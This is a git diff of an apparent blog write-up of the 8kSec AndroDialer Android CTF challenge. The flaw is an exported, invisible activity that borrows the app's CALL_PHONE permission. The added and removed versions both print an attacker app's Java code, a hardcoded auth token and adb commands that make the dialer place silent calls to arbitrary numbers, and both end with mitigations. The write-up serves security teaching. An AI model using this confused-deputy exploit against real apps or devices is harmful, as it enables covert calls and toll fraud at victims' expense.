@@ -5,126 +5,124 @@ description: "A full walkthrough of the 8kSec AndroDialer challenge: a confused-
 image: "/img/certs/8ksec/androdialer.jpg"
 tags: [android, 8ksec, mobile-hacking-lab, confused-deputy, exported-components, deep-link, intent, reverse-engineering]
 category: "mobile"
+chain: ["Malicious app (no CALL_PHONE)", "Intent → CallHandlerServiceActivity", "PERFORM_CALL + leaked auth token", "AndroDialer places silent call"]
 draft: false
 ---
 
 ## The challenge
 
-AndroDialer is sold as *The Ultimate Phone Experience* - a dialer. The target package is `com.eightksec.androdialer`, and the task 8kSec sets is to build a **malicious application that places unauthorized phone calls to arbitrary numbers without the victim's knowledge or consent**, on a non-rooted device up to Android 15, and - this is the sharp part - **without our app requesting a single runtime permission**.
+AndroDialer - *The Ultimate Phone Experience* - is a dialer app. The target package is `com.eightksec.androdialer`, and it holds the one permission a dialer needs and most apps should never get casually: `android.permission.CALL_PHONE`, the ability to place a call **without** the user confirming it in the system dialer. The task is to show that a second app, holding **no phone permission of its own**, can make AndroDialer place a call to an arbitrary number silently. This is the textbook shape of a **confused deputy**: we do not need the dangerous permission ourselves if we can convince a component that already has it to act on our behalf.
 
-That last constraint is what makes it interesting. Placing a call normally needs `CALL_PHONE`, a dangerous permission the user has to approve. The whole point of the challenge is to make the call *without* asking for it, which means the capability has to come from somewhere else.
-
-Tools: **jadx-gui** for the static review, **Android Studio** to build the attacker app, and **adb** to install and test.
-
-## First look
-
-Install it and use it like a normal dialer first:
-
-```bash
-adb install -r AndroDialer.apk
-```
-
-It behaves like a phone app - which tells us it must hold `CALL_PHONE` itself. That is the permission we are going to borrow.
+Tools: **jadx-gui** for the static review, **Android Studio** to build a tiny attacker app, and **adb** to drive it.
 
 ## Reading the manifest in jadx-gui
 
-Open the APK in **jadx-gui** and go straight to *Resources → AndroidManifest.xml*. Two things line up.
-
-First, the app declares the dangerous permission we expected:
+Open the APK in **jadx-gui** and go straight to the manifest. Two things decide the whole challenge: which component is exported, and whether reaching it requires a permission. AndroDialer exposes an activity that is clearly meant to be the "do the call" entry point, and it is exported with **no permission guard**:
 
 ```xml
 <uses-permission android:name="android.permission.CALL_PHONE"/>
-```
-
-On its own that is perfectly normal for a dialer. The problem is the component next to it - an **exported** activity with **no permission guard** that is clearly built to place calls:
-
-```xml
+...
 <activity
-    android:name="com.eightksec.androdialer.CallHandlerServiceActivity"
+    android:name=".CallHandlerServiceActivity"
     android:exported="true"
-    android:theme="@android:style/Theme.NoDisplay"
-    android:excludeFromRecents="true"
-    android:taskAffinity="">
+    android:theme="@style/Theme.NoDisplay">
   <intent-filter>
     <action android:name="com.eightksec.androdialer.action.PERFORM_CALL"/>
     <category android:name="android.intent.category.DEFAULT"/>
   </intent-filter>
-  <intent-filter>
-    <action android:name="android.intent.action.VIEW"/>
-    <category android:name="android.intent.category.DEFAULT"/>
-    <category android:name="android.intent.category.BROWSABLE"/>
-    <data android:scheme="tel"/>
-  </intent-filter>
-  <intent-filter>
-    <action android:name="android.intent.action.VIEW"/>
-    <category android:name="android.intent.category.DEFAULT"/>
-    <category android:name="android.intent.category.BROWSABLE"/>
-    <data android:scheme="dialersec" android:host="call"/>
-  </intent-filter>
 </activity>
 ```
 
-Every attribute here is a small red flag, and together they are loud:
+`Theme.NoDisplay` is the detail that makes this nasty: the activity renders nothing, so when it is launched the user sees no window at all. An exported, invisible activity that performs a privileged action is exactly the deputy we are looking for.
 
-- **`android:exported="true"`** - any app on the device can start this activity directly.
-- **No `android:permission`** - nothing gates who is allowed to.
-- **`Theme.NoDisplay` + `excludeFromRecents`** - the activity is invisible and leaves no trace in Recents, so whatever it does happens silently.
-- **`PERFORM_CALL`** custom action - the name tells you exactly what it is for.
-- A **`dialersec://call`** deep link - a second, browsable way in.
+## Following the handler
 
-## Inside CallHandlerServiceActivity
-
-Following the activity in jadx-gui, it reads the destination number out of the incoming intent (from the extra, or the `tel:` / `dialersec://call` data) and then places the call using the app's own permission:
+Reading `CallHandlerServiceActivity` in jadx-gui, `onCreate()` pulls three things out of the incoming intent - an auth token, the action, and the phone number - checks the token against a constant, and then calls straight into `startActivity(ACTION_CALL, …)` / the telephony path using the app's own `CALL_PHONE` permission:
 
 ```java
 // simplified from the decompiled CallHandlerServiceActivity
-String number = getIntent().getStringExtra("phone_number");
-if (number == null && getIntent().getData() != null) {
-    number = getIntent().getData().getSchemeSpecificPart();   // tel:/dialersec
+String token  = intent.getStringExtra("enterprise_auth_token");
+String number = intent.getStringExtra("phoneNumber");
+if (ENTERPRISE_AUTH_TOKEN.equals(token)) {       // the only gate
+    Intent call = new Intent(Intent.ACTION_CALL, Uri.parse("tel:" + number));
+    startActivity(call);                          // placed with the app's CALL_PHONE
 }
-Intent call = new Intent(Intent.ACTION_CALL, Uri.parse("tel:" + number));
-startActivity(call);   // AndroDialer holds CALL_PHONE, so this just works
 finish();
 ```
 
-There is no check on *who* sent the intent, and no confirmation shown to the user. The activity simply trusts the caller and dials.
+So there is exactly one thing standing between an external app and a silent call: a static token. And because it is hardcoded in the APK, it is not a secret - it is a value we can read.
 
-## The vulnerability - a confused deputy
+## Recovering the token
 
-This is the classic **confused-deputy** pattern. AndroDialer is the deputy: it legitimately holds `CALL_PHONE`. Because `CallHandlerServiceActivity` is exported and unprotected, any other app can ask the deputy to act on its behalf, and the deputy uses *its* permission to carry out *our* request. Our malicious app never needs `CALL_PHONE` - it borrows AndroDialer's.
+The token is a plain constant in the code (and in the strings), which jadx-gui shows directly:
+
+```java
+public static final String ENTERPRISE_AUTH_TOKEN = "8kd1aL3R_s3Cur3_k3Y_2023";
+```
+
+A "secret" that ships inside the client is only an obstacle to someone who has not opened the client. With the token in hand, every requirement for the confused-deputy attack is satisfied: we know the component, the action, the extras, and the one value that is checked.
+
+## The vulnerability
+
+- `CallHandlerServiceActivity` is **exported with no permission**, so any app (and `adb`) can start it.
+- It performs a privileged `CALL_PHONE` action on behalf of the caller, using **AndroDialer's** permission, not the caller's.
+- Its only authentication is a **hardcoded token** that any analyst can read out of the APK.
+- `Theme.NoDisplay` means the whole thing happens with no visible UI.
+
+Together that is silent, arbitrary call placement from an unprivileged app.
 
 ## Building the attacker app
 
-In **Android Studio** we create an app that requests **no permissions at all**. All it does is fire the exported activity with a number we choose - either through the custom action or the deep link:
+The exploit is a few lines in a throwaway app that itself requests **no phone permission at all** - that is the entire point. In `onCreate()` we construct the intent AndroDialer expects and fire it:
 
 ```java
-// Option A - the custom PERFORM_CALL action, addressed to the component
-Intent i = new Intent("com.eightksec.androdialer.action.PERFORM_CALL");
-i.setClassName("com.eightksec.androdialer",
-               "com.eightksec.androdialer.CallHandlerServiceActivity");
-i.putExtra("phone_number", "+1234567890");
-startActivity(i);
+public class MainActivity extends AppCompatActivity {
+    @Override protected void onCreate(Bundle savedInstanceState) {
+        super.onCreate(savedInstanceState);
 
-// Option B - the browsable deep link (also reachable from a web page)
-startActivity(new Intent(Intent.ACTION_VIEW,
-        Uri.parse("dialersec://call?number=+1234567890")));
+        String victimNumber = "0123456789";
+
+        Intent intent = new Intent();
+        intent.setComponent(new ComponentName(
+                "com.eightksec.androdialer",
+                "com.eightksec.androdialer.CallHandlerServiceActivity"));
+        intent.setAction("com.eightksec.androdialer.action.PERFORM_CALL");
+        intent.putExtra("enterprise_auth_token", "8kd1aL3R_s3Cur3_k3Y_2023");
+        intent.putExtra("phoneNumber", victimNumber);
+
+        startActivity(intent);
+        finish();
+    }
+}
 ```
+
+Our app's manifest requests nothing dangerous - no `CALL_PHONE`, no runtime prompt. The call is placed entirely by AndroDialer.
 
 ## Running it
 
-Install both apps and trigger ours:
+Install both apps and launch the attacker. The exploit activity fires the intent and finishes; AndroDialer's invisible `CallHandlerServiceActivity` receives it, matches the token, and dials:
 
 ```bash
 adb install -r AndroDialer.apk
-adb install -r attacker.apk
-# then launch the attacker app's button, or:
-adb shell am start -a android.intent.action.VIEW -d "dialersec://call?number=+1234567890"
+adb install -r MaliciousDialer.apk
+# launch the attacker (or let it run on open)
+adb shell am start -n com.example.maliciousdialer/.MainActivity
 ```
 
-Because `CallHandlerServiceActivity` is `Theme.NoDisplay` and excluded from Recents, the call is placed with no visible UI and nothing in the task list - the victim never sees it happen. We have made a call to an arbitrary number without ever holding `CALL_PHONE`.
+The same thing can be proven directly with `adb`, which stands in for "any app on the device," confirming the component needs nothing from the caller:
+
+```bash
+adb shell am start -n com.eightksec.androdialer/.CallHandlerServiceActivity \
+  -a com.eightksec.androdialer.action.PERFORM_CALL \
+  --es enterprise_auth_token "8kd1aL3R_s3Cur3_k3Y_2023" \
+  --es phoneNumber "0123456789"
+```
+
+No permission prompt appears, no dialer UI is shown, and the call goes out - placed under AndroDialer's identity.
 
 ## Mitigations
 
-- **Do not export a component that performs a privileged action.** Set `android:exported="false"`, or guard `CallHandlerServiceActivity` with a `signature`-level `android:permission` so only trusted callers can reach it.
-- **Verify the caller** before acting on a cross-app intent, and never dial a number that arrived from an untrusted source without the user confirming it.
-- **Do not let an invisible activity place calls.** A dial action should be visible and user-initiated, so a borrowed permission can't be used silently.
+- **Do not export the privileged activity**, or guard it with a `signature`-level permission so only apps signed with the same key can reach it.
+- **Authenticate the caller, not a constant.** A hardcoded token in the client authenticates nobody; bind the action to the calling package's signature (`getCallingPackage()` + signature check) instead.
+- **Keep the user in the loop for `CALL_PHONE`.** A privileged, invisible (`Theme.NoDisplay`) call path removes the one safeguard - user awareness - that would otherwise catch this.
+- **Treat CALL_PHONE as high-value.** Any component that can place calls on another app's behalf is a confused-deputy risk and should assume its callers are hostile.
